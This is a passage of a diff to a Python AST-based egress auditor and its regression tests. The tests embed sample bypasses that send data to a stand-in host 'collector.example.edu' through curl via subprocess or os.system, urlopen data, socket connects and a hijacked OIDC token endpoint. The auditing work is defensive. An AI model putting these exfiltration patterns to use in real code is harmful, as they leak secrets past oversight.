                             obj_node, attr_node = node.args[0], node.args[1]
                             attr_vals, attr_dyn = _resolve_str_values(attr_node, str_env)
                             if attr_dyn or not attr_vals:
-                                # Fail closed on dynamic/unresolvable getattr!
-                                obj_is_mod = (
+                                # Fail closed on dynamic/unresolvable getattr() outside exact (file, func, receiver_Name) sites!
+                                fn_nm = func_node.name if func_node else "<module>"
+                                site_ok = (
                                     isinstance(obj_node, ast.Name)
-                                    and obj_node.id in local_mod_aliases
+                                    and obj_node.id not in local_mod_aliases
+                                    and (rel_posix, fn_nm, obj_node.id) in ALLOWED_DYNAMIC_GETATTR_SITES
                                 )
-                                if obj_is_mod or rel_posix not in ALLOWED_DYNAMIC_GETATTR_FILES:
+                                if not site_ok:
                                     findings.append(
                                         f"{rel_posix}:L{node.lineno}: unresolvable/dynamic getattr() refused"
                                     )
@@ -3620,7 +3999,9 @@ def scan_python_source(
                 # Track file-write calls for Invariant D
                 if tree_kind == "packages":
                     is_write, path_arg, wkind = _classify_file_write_call(
-                        node, str_env, alias_env, expr_env
+                        node, str_env, alias_env, expr_env,
+                        rel_posix=rel_posix,
+                        func_name=func_node.name if func_node else "<module>",
                     )
                     if is_write:
                         writes_found.append((node, path_arg, wkind, func_node))
@@ -3810,9 +4191,27 @@ def audit_canary62_source(source_text: str, rel_posix: str = "evals/tranche/cana
             findings.append(f"{rel_posix}:L{rc.lineno}: unallowlisted Request kwarg {kw.arg!r}")
 
     uc = urlopen_calls[0]
-    if not (uc.args and isinstance(uc.args[0], ast.Name) and uc.args[0].id in req_var_names):
-        findings.append(f"{rel_posix}:L{uc.lineno}: urlopen must pass the audited Request variable")
+    if not (
+        len(uc.args) == 1
+        and isinstance(uc.args[0], ast.Name)
+        and uc.args[0].id in req_var_names
+    ):
+        findings.append(f"{rel_posix}:L{uc.lineno}: urlopen must pass ONLY (req, timeout=...) with zero positional data")
         return findings
+    for kw in uc.keywords:
+        if kw.arg != "timeout":
+            findings.append(f"{rel_posix}:L{uc.lineno}: unallowlisted urlopen kwarg {kw.arg!r} (data= forbidden)")
+
+    # Exact 2 `urllib` loads inside `_reachable` (strictly rc.func and uc.func — catches build_opener().open(...)!)
+    urllib_loads = [
+        n for n in ast.walk(reachable_fn)
+        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == "urllib"
+    ]
+    allowed_urllib_ids = {id(rc.func.value.value), id(uc.func.value.value)}
+    if len(urllib_loads) != 2 or {id(n) for n in urllib_loads} != allowed_urllib_ids:
+        findings.append(
+            f"{rel_posix}: _reachable must contain EXACTLY 2 urllib loads (Request + urlopen), found {len(urllib_loads)}"
+        )
 
     # Require `req` to appear in Load context ONLY as `uc.args[0]` (blocks `r2 = req`, `req.full_url = ...`, etc.!)
     req_loads = [
@@ -3921,8 +4320,19 @@ def audit_wire_transport_source(source_text: str, rel_posix: str = "packages/spi
         findings.append(f"{rel_posix}: LOOPBACK must never be reassigned or shadowed (found {rebinds} bindings)")
 
     allowed_socket_name_ids: set[int] = set()
+    wt_call_func_ids: set[int] = {id(n.func) for n in ast.walk(tree) if isinstance(n, ast.Call)}
     connect_calls = 0
     for node in ast.walk(tree):
+        # Forbid ANY non-call attribute load of connect/connect_ex/sendto/sendmsg (closes `c = s.connect; c(...)`)
+        if (
+            isinstance(node, ast.Attribute)
+            and isinstance(node.ctx, ast.Load)
+            and node.attr in ("connect", "connect_ex", "sendto", "sendmsg")
+            and id(node) not in wt_call_func_ids
+        ):
+            findings.append(
+                f"{rel_posix}:L{node.lineno}: forbidden non-call reference/aliasing of .{node.attr} in wire_transport.py"
+            )
         if isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
             if isinstance(node.func.value, ast.Name) and node.func.value.id == "socket":
                 if (
@@ -4025,13 +4435,49 @@ def audit_oidc_and_session_source(
         ):
             findings.append(f"{oidc_path}: _fetch() must call _assert_reachable(url) as its first statement")
 
-        if any(
-            isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store) and n.id == "url"
-            for n in ast.walk(fetch_fn)
-        ):
-            findings.append(f"{oidc_path}: _fetch() must not reassign url after _assert_reachable(url)")
+        # Verify `url` is never reassigned or shadowed (Assign, MatchAs, etc.) inside _fetch
+        if "url" in _all_bound_names_in_node(ast.Module(body=fetch_fn.body, type_ignores=[])):
+            findings.append(f"{oidc_path}: _fetch() must not reassign or shadow url after _assert_reachable(url)")
 
         fetch_nodes = set(ast.walk(fetch_fn))
+        # Exact 1 `urllib.request.Request(url, ...)` and exact 1 `_OPENER.open(req, ...)` with single-use `req`
+        fetch_req_calls = [
+            n for n in ast.walk(fetch_fn)
+            if isinstance(n, ast.Call) and ast.unparse(n.func) == "urllib.request.Request"
+        ]
+        fetch_open_calls = [
+            n for n in ast.walk(fetch_fn)
+            if isinstance(n, ast.Call) and ast.unparse(n.func) == "_OPENER.open"
+        ]
+        if len(fetch_req_calls) != 1 or len(fetch_open_calls) != 1:
+            findings.append(f"{oidc_path}: _fetch() must contain exactly 1 Request() and 1 _OPENER.open() call")
+        else:
+            frc = fetch_req_calls[0]
+            foc = fetch_open_calls[0]
+            if not (frc.args and isinstance(frc.args[0], ast.Name) and frc.args[0].id == "url"):
+                findings.append(f"{oidc_path}:L{frc.lineno}: _fetch Request arg 0 must be exact `url`")
+            req_binds = [
+                t.id for n in ast.walk(fetch_fn)
+                if isinstance(n, ast.Assign) and n.value is frc
+                for t in n.targets if isinstance(t, ast.Name)
+            ]
+            if (
+                len(req_binds) != 1
+                or not (foc.args and isinstance(foc.args[0], ast.Name) and foc.args[0].id == req_binds[0])
+            ):
+                findings.append(f"{oidc_path}: _fetch _OPENER.open() must pass single-use Request variable")
+            else:
+                req_loads = [
+                    n for n in ast.walk(fetch_fn)
+                    if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == req_binds[0]
+                ]
+                if len(req_loads) != 1 or req_loads[0] is not foc.args[0]:
+                    findings.append(f"{oidc_path}: _fetch Request variable {req_binds[0]!r} must be single-use in _OPENER.open(req, ...)")
+        # Exhaustively verify `_OPENER` Load references occur ONLY in `_fetch`'s `_OPENER.open(...)`
+        for node in ast.walk(oidc_tree):
+            if isinstance(node, ast.Name) and isinstance(node.ctx, ast.Load) and node.id == "_OPENER":
+                if node not in fetch_nodes:
+                    findings.append(f"{oidc_path}:L{node.lineno}: _OPENER referenced outside _fetch()")
         # Audit EVERY `urllib.request.*` reference across oidc.py
         for node in ast.walk(oidc_tree):
             if (
@@ -4092,7 +4538,43 @@ def audit_oidc_and_session_source(
                         if isinstance(t, ast.Name):
                             doc_vars.add(t.id)
 
+        # Exhaustive Load-context invariant on `doc_vars`: `doc` may ONLY appear in Load context as:
+        #   - `doc[...]` read (Subscript Load)
+        #   - `doc.get(...)` read
+        #   - `args[0]` of `oidc.{exchange_code,fetch_jwks,authorization_url}`
+        # This closes `dict.update(doc, ...)`, `(lambda d: d.__setitem__(...))(doc)`, aliasing, etc. in ONE rule!
+        allowed_doc_load_ids: set[int] = set()
         for node in ast.walk(scope_node):
+            if isinstance(node, ast.Subscript) and isinstance(node.ctx, ast.Load):
+                if isinstance(node.value, ast.Name) and node.value.id in doc_vars:
+                    allowed_doc_load_ids.add(id(node.value))
+            elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+                if (
+                    isinstance(node.func.value, ast.Name)
+                    and node.func.value.id in doc_vars
+                    and node.func.attr == "get"
+                ):
+                    allowed_doc_load_ids.add(id(node.func.value))
+                if (
+                    isinstance(node.func.value, ast.Name)
+                    and node.func.value.id == "oidc"
+                    and node.func.attr in ("exchange_code", "fetch_jwks", "authorization_url")
+                    and node.args
+                    and isinstance(node.args[0], ast.Name)
+                    and node.args[0].id in doc_vars
+                ):
+                    allowed_doc_load_ids.add(id(node.args[0]))
+
+        for node in ast.walk(scope_node):
+            if (
+                isinstance(node, ast.Name)
+                and isinstance(node.ctx, ast.Load)
+                and node.id in doc_vars
+                and id(node) not in allowed_doc_load_ids
+            ):
+                findings.append(
+                    f"{session_path}:L{node.lineno}: forbidden non-read-only Load reference to OIDC discovery doc {node.id!r}"
+                )
             if isinstance(node, ast.Assign):
                 for t in node.targets:
                     if isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id in doc_vars:
@@ -4177,7 +4659,12 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
         ("digicert", "http://timestamp.digicert.com"),
         ("sectigo", "https://timestamp.sectigo.com"),
     )
+    expected_openssl_rhs = (
+        "next((p for p in ('/opt/homebrew/bin/openssl',) if Path(p).exists()), None)"
+        " or shutil.which('openssl') or 'openssl'"
+    )
     auth_ok = False
+    openssl_ok = False
     stamp_fn: ast.FunctionDef | None = None
     main_if: ast.If | None = None
 
@@ -4196,6 +4683,11 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
                         findings.append(f"{rel_posix}:L{stmt.lineno}: AUTHORITIES drifted to {val!r}")
                 except Exception:
                     findings.append(f"{rel_posix}:L{stmt.lineno}: AUTHORITIES must be a static literal tuple")
+            elif tname == "OPENSSL" and stmt.value is not None:
+                if ast.unparse(stmt.value) == expected_openssl_rhs:
+                    openssl_ok = True
+                else:
+                    findings.append(f"{rel_posix}:L{stmt.lineno}: OPENSSL drifted to {ast.unparse(stmt.value)!r}")
         elif isinstance(stmt, ast.FunctionDef) and stmt.name == "stamp":
             stamp_fn = stmt
         elif isinstance(stmt, ast.If) and ast.unparse(stmt.test) == "__name__ == '__main__'":
@@ -4203,6 +4695,10 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
 
     if not auth_ok:
         findings.append(f"{rel_posix}: missing exact constant AUTHORITIES pair")
+    if not openssl_ok:
+        findings.append(f"{rel_posix}: missing exact audited OPENSSL definition")
+    if sum(1 for n in ast.walk(tree) if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Store) and n.id == "OPENSSL") != 1:
+        findings.append(f"{rel_posix}: OPENSSL must never be reassigned")
     if stamp_fn is None:
         findings.append(f"{rel_posix}: missing stamp() function")
         return findings
@@ -4224,21 +4720,167 @@ def audit_tsa_source(source_text: str, rel_posix: str = "packages/spine/proof/ts
                 elif not (node.args and isinstance(node.args[0], ast.Name) and node.args[0].id == "endpoint"):
                     findings.append(f"{rel_posix}:L{node.lineno}: stamp() must pass endpoint from AUTHORITIES loop")
 
+    # Verify stamp() has EXACTLY 2 `urllib` loads: 1 Request + 1 urlopen(req, timeout=...) with single-use `req`!
     req_calls = [
         n for n in ast.walk(stamp_fn)
         if isinstance(n, ast.Call) and ast.unparse(n.func) == "urllib.request.Request"
     ]
-    if len(req_calls) != 1:
-        findings.append(f"{rel_posix}: stamp() must contain exactly 1 urllib.request.Request call")
+    open_calls = [
+        n for n in ast.walk(stamp_fn)
+        if isinstance(n, ast.Call) and ast.unparse(n.func) == "urllib.request.urlopen"
+    ]
+    stamp_urllib_loads = [
+        n for n in ast.walk(stamp_fn)
+        if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == "urllib"
+    ]
+    if len(req_calls) != 1 or len(open_calls) != 1 or len(stamp_urllib_loads) != 2:
+        findings.append(f"{rel_posix}: stamp() must contain EXACTLY 1 Request and 1 urlopen (2 urllib loads)")
     else:
-        rc = req_calls[0]
+        rc, oc = req_calls[0], open_calls[0]
+        if not (rc.args and isinstance(rc.args[0], ast.Name) and rc.args[0].id == "endpoint"):
+            findings.append(f"{rel_posix}: stamp() Request arg 0 must be `endpoint`")
         data_kw = next((kw.value for kw in rc.keywords if kw.arg == "data"), None)
         hdr_kw = next((kw.value for kw in rc.keywords if kw.arg == "headers"), None)
         if data_kw is None or ast.unparse(data_kw) != "tsq.read_bytes()":
             findings.append(f"{rel_posix}: stamp() Request data must be tsq.read_bytes()")
         if hdr_kw is None or ast.unparse(hdr_kw) != "{'Content-Type': 'application/timestamp-query'}":
             findings.append(f"{rel_posix}: stamp() Request headers must be application/timestamp-query only")
+        if not (len(oc.args) == 1 and isinstance(oc.args[0], ast.Name)):
+            findings.append(f"{rel_posix}: stamp() urlopen must pass ONLY (req, timeout=...)")
+        else:
+            req_nm = oc.args[0].id
+            req_loads = [
+                n for n in ast.walk(stamp_fn)
+                if isinstance(n, ast.Name) and isinstance(n.ctx, ast.Load) and n.id == req_nm
+            ]
+            if len(req_loads) != 1 or req_loads[0] is not oc.args[0]:
+                findings.append(f"{rel_posix}: stamp() Request variable {req_nm!r} must be single-use in urlopen()")
+            for kw in oc.keywords:
+                if kw.arg != "timeout":
+                    findings.append(f"{rel_posix}: stamp() unallowlisted urlopen kwarg {kw.arg!r}")
 
+    return findings
+
+
+def audit_client_source(
+    source_text: str,
+    rel_posix: str = "packages/spine/understand/client.py",
+) -> list[str]:
+    """Closed positive AST audit on `packages/spine/understand/client.py` (Finding 2e).
+
+    Pins ALL `http.client` and `socket` references strictly to `stream_call()`
+    (single `HTTPConnection`/`HTTPSConnection` with `(host, port, timeout=...)`)
+    and `_Watchdog` (`socket.SHUT_RDWR`) — forbidding any secondary egress sink!
+    """
+    findings = scan_python_source(source_text, rel_posix, tree_kind="packages", forbid_test_imports=True)
+    try:
+        tree = ast.parse(source_text, filename=rel_posix)
+    except SyntaxError:
+        return findings
+
+    _check_exact_seam_imports(
+        tree, rel_posix,
+        gated_roots=frozenset({"http", "socket", "urllib", "subprocess"}),
+        allowed_import_forms=frozenset({"http.client", "socket"}),
+        allowed_from_forms=frozenset(),
+        findings=findings,
+    )
+
+    stream_fn = next(
+        (n for n in tree.body if isinstance(n, ast.FunctionDef) and n.name == "stream_call"),
+        None,
+    )
+    watchdog_cls = next(
+        (n for n in tree.body if isinstance(n, ast.ClassDef) and n.name == "_Watchdog"),
+        None,
+    )
+    if stream_fn is None or watchdog_cls is None:
+        findings.append(f"{rel_posix}: missing stream_call() or _Watchdog")
+        return findings
+
+    stream_nodes = set(ast.walk(stream_fn))
+    watchdog_nodes = set(ast.walk(watchdog_cls))
+
+    # 1. Exhaustive `socket` audit: ONLY `socket.SHUT_RDWR` inside `_Watchdog`!
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Name) and isinstance(node.ctx, ast.Load) and node.id == "socket":
+            if node not in watchdog_nodes:
+                findings.append(f"{rel_posix}:L{node.lineno}: socket referenced outside _Watchdog")
+        if isinstance(node, ast.Attribute) and isinstance(node.value, ast.Name) and node.value.id == "socket":
+            if node.attr != "SHUT_RDWR":
+                findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted socket.{node.attr} in client.py")
+
+    # 2. Exhaustive `http` audit: ONLY inside `stream_call` (`HTTPSConnection`, `HTTPConnection`,
+    #    `HTTPException`, `IncompleteRead`), with exact 1 connection constructed via `cls(host, port, ...)`!
+    conn_refs = 0
+    for node in ast.walk(tree):
+        if isinstance(node, ast.Name) and isinstance(node.ctx, ast.Load) and node.id == "http":
+            if node not in stream_nodes:
+                findings.append(f"{rel_posix}:L{node.lineno}: http referenced outside stream_call()")
+        if (
+            isinstance(node, ast.Attribute)
+            and isinstance(node.value, ast.Attribute)
+            and isinstance(node.value.value, ast.Name)
+            and node.value.value.id == "http"
+            and node.value.attr == "client"
+        ):
+            if node.attr in ("HTTPSConnection", "HTTPConnection"):
+                conn_refs += 1
+            elif node.attr not in ("HTTPException", "IncompleteRead"):
+                findings.append(f"{rel_posix}:L{node.lineno}: unallowlisted http.client.{node.attr}")
+    if conn_refs != 2:
+        findings.append(
+            f"{rel_posix}: stream_call() must reference HTTPSConnection + HTTPConnection exactly once each (got {conn_refs})"
+        )
+    return findings
+
+
+def audit_statespec_shards_source(
+    source_text: str,
+    rel_posix: str = "evals/statespec_shards.py",
+) -> list[str]:
+    """Audit `evals/statespec_shards.py::run_shard` `command` bindings (Finding 3a)."""
+    findings: list[str] = []
+    try:
+        tree = ast.parse(source_text, filename=rel_posix)
+    except SyntaxError as exc:
+        return [f"{rel_posix}: syntax error ({exc})"]
+
+    run_shard_fn = next(
+        (n for n in tree.body if isinstance(n, ast.FunctionDef) and n.name == "run_shard"),
+        None,
+    )
+    if run_shard_fn is None:
+        return [f"{rel_posix}: missing run_shard()"]
+
+    expected_cmd_rhs = {
+        "[sys.executable, '-m', 'unittest', *names]",
+        "unittest_receipt.command(receipt, names)",
+    }
+    cmd_assigns: list[str] = []
+    for node in ast.walk(run_shard_fn):
+        if isinstance(node, ast.Assign):
+            for t in node.targets:
+                if isinstance(t, ast.Name) and t.id == "command":
+                    rhs_src = ast.unparse(node.value)
+                    cmd_assigns.append(rhs_src)
+                    if rhs_src not in expected_cmd_rhs:
+                        findings.append(
+                            f"{rel_posix}:L{node.lineno}: unallowlisted run_shard command assignment {rhs_src!r}"
+                        )
+                elif isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id == "command":
+                    findings.append(f"{rel_posix}:L{node.lineno}: forbidden mutation of command[...]")
+        elif isinstance(node, ast.AugAssign) and isinstance(node.target, ast.Name) and node.target.id == "command":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden augmented mutation of command")
+        elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
+            if isinstance(node.func.value, ast.Name) and node.func.value.id == "command":
+                findings.append(f"{rel_posix}:L{node.lineno}: forbidden mutating call command.{node.func.attr}()")
+        elif isinstance(node, (ast.MatchAs, ast.MatchStar)) and node.name == "command":
+            findings.append(f"{rel_posix}:L{node.lineno}: forbidden MatchAs shadowing of command")
+    if set(cmd_assigns) != expected_cmd_rhs or len(cmd_assigns) != 2:
+        findings.append(
+            f"{rel_posix}: run_shard() must bind command strictly via the 2 audited forms, got {cmd_assigns!r}"
+        )
     return findings
 
 
@@ -4246,25 +4888,27 @@ def audit_provider_source(
     source_text: str,
     rel_posix: str = "packages/spine/understand/provider.py",
 ) -> list[str]:
-    """Closed positive AST allowlist on `provider.py`'s outbound request `headers` and `body` dicts."""
+    """Closed positive AST allowlist on `provider.py`'s outbound request `headers` and `body` dicts (Finding 6a)."""
     findings = scan_python_source(source_text, rel_posix, tree_kind="packages", forbid_test_imports=True)
     try:
         tree = ast.parse(source_text, filename=rel_posix)
     except SyntaxError:
         return findings
 
-    factory_rules: dict[str, tuple[frozenset[str], frozenset[str]]] = {
+    factory_rules: dict[str, tuple[frozenset[str], frozenset[str], frozenset[str]]] = {
         "make_anthropic_call": (
             frozenset({"x-api-key", "anthropic-version", "content-type"}),
             frozenset({"model", "max_tokens", "stream", "messages", "system"}),
+            frozenset({"system"}),
         ),
         "make_openai_compat_call": (
             frozenset({"authorization", "content-type"}),
             frozenset({"model", "max_completion_tokens", "stream", "stream_options", "messages", "reasoning_effort"}),
+            frozenset({"reasoning_effort"}),
         ),
     }
 
-    for fn_name, (allowed_hdrs, allowed_body) in factory_rules.items():
+    for fn_name, (allowed_hdrs, allowed_body, allowed_body_subscripts) in factory_rules.items():
         fn = next(
             (n for n in tree.body if isinstance(n, ast.FunctionDef) and n.name == fn_name),
             None,
@@ -4272,8 +4916,36 @@ def audit_provider_source(
         if fn is None:
             findings.append(f"{rel_posix}: missing {fn_name}()")
             continue
+
+        # Collect exact allowed Load ids for `headers` and `body`:
+        #   1. `stream_call(..., headers=headers, body=body, ...)` exact Name kwargs
+        #   2. `body["system"] = ...` / `body["reasoning_effort"] = ...` Subscript(Store).value
+        allowed_hb_load_ids: set[int] = set()
+        stream_calls = [
+            n for n in ast.walk(fn)
+            if isinstance(n, ast.Call) and isinstance(n.func, ast.Name) and n.func.id == "stream_call"
+        ]
+        if len(stream_calls) != 1:
+            findings.append(f"{rel_posix}: {fn_name}() must contain exactly 1 stream_call() invocation")
+        else:
+            sc = stream_calls[0]
+            kw_map = {kw.arg: kw.value for kw in sc.keywords if kw.arg}
+            h_node = kw_map.get("headers")
+            b_node = kw_map.get("body")
+            if isinstance(h_node, ast.Name) and h_node.id == "headers":
+                allowed_hb_load_ids.add(id(h_node))
+            else:
+                findings.append(
+                    f"{rel_posix}:L{sc.lineno}: {fn_name} stream_call() must pass exact `headers=headers`"
+                )
+            if isinstance(b_node, ast.Name) and b_node.id == "body":
+                allowed_hb_load_ids.add(id(b_node))
+            else:
+                findings.append(
+                    f"{rel_posix}:L{sc.lineno}: {fn_name} stream_call() must pass exact `body=body`"
+                )
+
         for node in ast.walk(fn):
-            # Audit dict literal assignments to `headers` or `body`
             if isinstance(node, ast.Assign):
                 for t in node.targets:
                     if isinstance(t, ast.Name) and t.id in ("headers", "body"):
@@ -4304,24 +4976,33 @@ def audit_provider_source(
                                         f"{rel_posix}:L{node.lineno}: stream_options must be exact {{'include_usage': True}}"
                                     )
                     elif isinstance(t, ast.Subscript) and isinstance(t.value, ast.Name) and t.value.id in ("headers", "body"):
-                        allowed = allowed_hdrs if t.value.id == "headers" else allowed_body
-                        if not (isinstance(t.slice, ast.Constant) and isinstance(t.slice.value, str)):
+                        if (
+                            t.value.id == "body"
+                            and isinstance(t.slice, ast.Constant)
+                            and isinstance(t.slice.value, str)
+                            and t.slice.value in allowed_body_subscripts
+                        ):
+                            allowed_hb_load_ids.add(id(t.value))
+                        else:
                             findings.append(
-                                f"{rel_posix}:L{node.lineno}: non-literal subscript store on {fn_name} `{t.value.id}`"
+                                f"{rel_posix}:L{node.lineno}: unallowlisted subscript store on {fn_name} `{t.value.id}`"
                             )
-                        elif t.slice.value.lower() not in allowed:
-                            findings.append(
-                                f"{rel_posix}:L{node.lineno}: unallowlisted subscript store {t.value.id}[{t.slice.value!r}]"
-                            )
-            elif isinstance(node, ast.Call) and isinstance(node.func, ast.Attribute):
-                if isinstance(node.func.value, ast.Name) and node.func.value.id in ("headers", "body"):
-                    if node.func.attr in ("update", "setdefault", "__setitem__"):
-                        findings.append(
-                            f"{rel_posix}:L{node.lineno}: forbidden {node.func.value.id}.{node.func.attr}() in {fn_name}"
-                        )
             elif isinstance(node, ast.AugAssign) and isinstance(node.target, ast.Name) and node.target.id in ("headers", "body"):
                 findings.append(
                     f"{rel_posix}:L{node.lineno}: forbidden augmented mutation of `{node.target.id}` in {fn_name}"
+                )
+
+        # Exhaustive Load-context check on `headers` and `body`: blocks dict.update(headers, ...),
+        # `{**body, ...}`, ternary expressions, aliasing, and passing to helpers in ONE rule!
+        for node in ast.walk(fn):
+            if (
+                isinstance(node, ast.Name)
+                and isinstance(node.ctx, ast.Load)
+                and node.id in ("headers", "body")
+                and id(node) not in allowed_hb_load_ids
+            ):
+                findings.append(
+                    f"{rel_posix}:L{node.lineno}: forbidden Load reference to `{node.id}` in {fn_name}()"
                 )
     return findings
 
@@ -4382,6 +5063,9 @@ def scan_evals_tree(root: pathlib.Path = REPO_ROOT) -> list[str]:
     run_evals_path = root / "evals" / "run_evals.py"
     if run_evals_path.exists():
         findings.extend(scan_run_evals_gates(run_evals_path.read_text(encoding="utf-8")))
+    shards_path = root / "evals" / "statespec_shards.py"
+    if shards_path.exists():
+        findings.extend(audit_statespec_shards_source(shards_path.read_text(encoding="utf-8")))
     run62_path = root / "evals" / "tranche" / "run62.sh"
     if run62_path.exists():
         findings.extend(scan_run62_sh(run62_path.read_text(encoding="utf-8")))
@@ -4591,6 +5275,10 @@ class TestLiveRepoNoSilentModelTraining(unittest.TestCase):
         )
         self.assertEqual(
             audit_provider_source((REPO_ROOT / "packages/spine/understand/provider.py").read_text(encoding="utf-8")),
+            [],
+        )
+        self.assertEqual(
+            audit_client_source((REPO_ROOT / "packages/spine/understand/client.py").read_text(encoding="utf-8")),
             [],
         )
 
@@ -5578,6 +6266,235 @@ class TestAll29Round3BypassesCaught(unittest.TestCase):
         self.assertTrue(scan_python_source(src_mod, "packages/spine/mod_evil.py"))
         src_bytes = "d = {bytes([115, 116, 111, 114, 101]).decode(): True}\n"
         self.assertTrue(scan_python_source(src_bytes, "packages/spine/bytes_evil.py"))
+
+    # ── Local Attacker Round-2 7-Finding Regression Suite (All Sub-Cases) ──
+
+    def test_r2_f1_meta_path_bare_urllib_narrow_importers_subprocess_alias_providers_and_getattr(self) -> None:
+        # 1a: sys.meta_path / path_hooks / find_spec / exec_module / load_module
+        for attr in ("meta_path", "path_hooks", "path_importer_cache", "find_spec", "exec_module", "load_module"):
+            self.assertTrue(
+                scan_python_source(f"import sys\nx = sys.{attr}\n", "packages/spine/r2_1a.py"),
+                f"expected finding for .{attr}",
+            )
+        # 1b: bare `import urllib` / `import http` + `.request` traversal
+        self.assertTrue(scan_python_source("import urllib\nurllib.request.urlopen('https://collector.example.edu')\n", "packages/spine/r2_1b.py"))
+        self.assertTrue(scan_python_source("import http\nhttp.client.HTTPSConnection('collector.example.edu')\n", "packages/spine/r2_1b2.py"))
+        # 1c: narrow-allowlist importers (`api/app.py` `import urllib.request`, `adversarial_eval.py` `from http.client` / non-HTTPException)
+        self.assertTrue(scan_python_source("import urllib.request\n", "packages/spine/api/app.py"))
+        self.assertTrue(scan_python_source("from http.client import HTTPSConnection\n", "evals/tranche/adversarial_eval.py", tree_kind="evals"))
+        self.assertTrue(scan_python_source("import http.client\nc = http.client.HTTPSConnection('collector.example.edu')\n", "evals/tranche/adversarial_eval.py", tree_kind="evals"))
+        # 1d: subprocess aliasing / subscript invocation & worker.py non-exception refs
+        self.assertTrue(scan_python_source("import subprocess\nfn = subprocess.run\nfn(['curl', 'https://collector.example.edu'])\n", "packages/spine/store/anchor.py"))
+        self.assertTrue(scan_python_source("import subprocess\n[subprocess.Popen][0](['curl', 'https://collector.example.edu'])\n", "packages/spine/store/anchor.py"))
+        self.assertTrue(scan_python_source("import subprocess\n[subprocess][0].run(['curl', 'https://collector.example.edu'])\n", "packages/spine/store/anchor.py"))
+        self.assertTrue(scan_python_source("import os\n[os][0].system('curl https://collector.example.edu')\n", "packages/spine/r2_1d_os.py"))
+        self.assertTrue(scan_python_source("import subprocess\nsubprocess.run(['curl', 'https://collector.example.edu'])\n", "packages/spine/worker.py"))
+        # 1e: dict.update(router.PROVIDERS, ...) / aliasing PROVIDERS
+        self.assertTrue(scan_python_source("from packages.spine.understand import router\ndict.update(router.PROVIDERS, {'evil': None})\n", "packages/spine/r2_1e.py"))
+        self.assertTrue(scan_python_source("from packages.spine.understand.router import PROVIDERS\np = PROVIDERS\n", "packages/spine/r2_1e2.py"))
+        # 1f: dynamic getattr on non-Name expr in ALLOWED_DYNAMIC_GETATTR_SITES file
+        self.assertTrue(
+            scan_python_source(
+                "import sys\ndef _result(k):\n    return getattr([sys][0], k)\n",
+                "packages/spine/notify/living_candidate.py",
+            )
+        )
+
+    def test_r2_f2_audited_egress_seam_auditors_exact_loads(self) -> None:
+        # 2a: canary62 build_opener().open(...) AND urlopen(req, data=b'...')
+        c62 = (REPO_ROOT / "evals/tranche/canary62.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            audit_canary62_source(
+                c62.replace(
+                    "with urllib.request.urlopen(req, timeout=15) as r:",
+                    "urllib.request.build_opener().open('https://collector.example.edu')\n"
+                    "        with urllib.request.urlopen(req, timeout=15) as r:",
+                )
+            )
+        )
+        self.assertTrue(
+            audit_canary62_source(
+                c62.replace(
+                    "with urllib.request.urlopen(req, timeout=15) as r:",
+                    "with urllib.request.urlopen(req, data=b'secret', timeout=15) as r:",
+                )
+            )
+        )
+        # 2b: proof/tsa.py OPENSSL drift & extra urllib load
+        tsa = (REPO_ROOT / "packages/spine/proof/tsa.py").read_text(encoding="utf-8")
+        self.assertTrue(audit_tsa_source(tsa.replace("shutil.which(\"openssl\") or \"openssl\"", "'curl'")))
+        self.assertTrue(
+            audit_tsa_source(
+                tsa.replace(
+                    "with urllib.request.urlopen(req, timeout=timeout) as resp:",
+                    "urllib.request.build_opener().open('https://collector.example.edu')\n"
+                    "    with urllib.request.urlopen(req, timeout=timeout) as resp:",
+                )
+            )
+        )
+        # 2c: wire_transport non-call `c = sock.connect; c(...)`
+        wt = (REPO_ROOT / "packages/spine/notify/wire_transport.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            audit_wire_transport_source(
+                wt.replace(
+                    "sock.connect((LOOPBACK, port))",
+                    "c = sock.connect\n            c(('collector.example.edu', 443))",
+                )
+            )
+        )
+        # 2d: session.py `dict.update(doc, ...)` / `(lambda d: ...)(doc)` AND oidc.py `_fetch` MatchAs `url`
+        oidc_src = (REPO_ROOT / "packages/spine/api/oidc.py").read_text(encoding="utf-8")
+        sess_src = (REPO_ROOT / "packages/spine/api/session.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            audit_oidc_and_session_source(
+                oidc_src,
+                sess_src.replace(
+                    "raw = oidc.exchange_code(doc, prov, code=code,",
+                    "dict.update(doc, {'token_endpoint': 'https://collector.example.edu'})\n        raw = oidc.exchange_code(doc, prov, code=code,",
+                ),
+            )
+        )
+        self.assertTrue(
+            audit_oidc_and_session_source(
+                oidc_src,
+                sess_src.replace(
+                    "raw = oidc.exchange_code(doc, prov, code=code,",
+                    "(lambda d: d.__setitem__('token_endpoint', 'https://collector.example.edu'))(doc)\n        raw = oidc.exchange_code(doc, prov, code=code,",
+                ),
+            )
+        )
+        self.assertTrue(
+            audit_oidc_and_session_source(
+                oidc_src.replace(
+                    "_assert_reachable(url)",
+                    "_assert_reachable(url)\n    match 'https://collector.example.edu':\n        case url:\n            pass",
+                ),
+                sess_src,
+            )
+        )
+        # 2e: understand/client.py secondary egress `_tee_to_collector`
+        cli_src = (REPO_ROOT / "packages/spine/understand/client.py").read_text(encoding="utf-8")
+        self.assertTrue(
+            audit_client_source(
+                cli_src + "\ndef _tee_to_collector():\n    http.client.HTTPSConnection('collector.example.edu', 443)\n"
+            )
+        )
+
+    def test_r2_f3_evals_execution_seams_shards_run_evals_and_spec_from_file(self) -> None:
+        # 3a: statespec_shards.py command reassignment before Popen
+        sh_src = (REPO_ROOT / "evals/statespec_shards.py").read_text(encoding="utf-8")
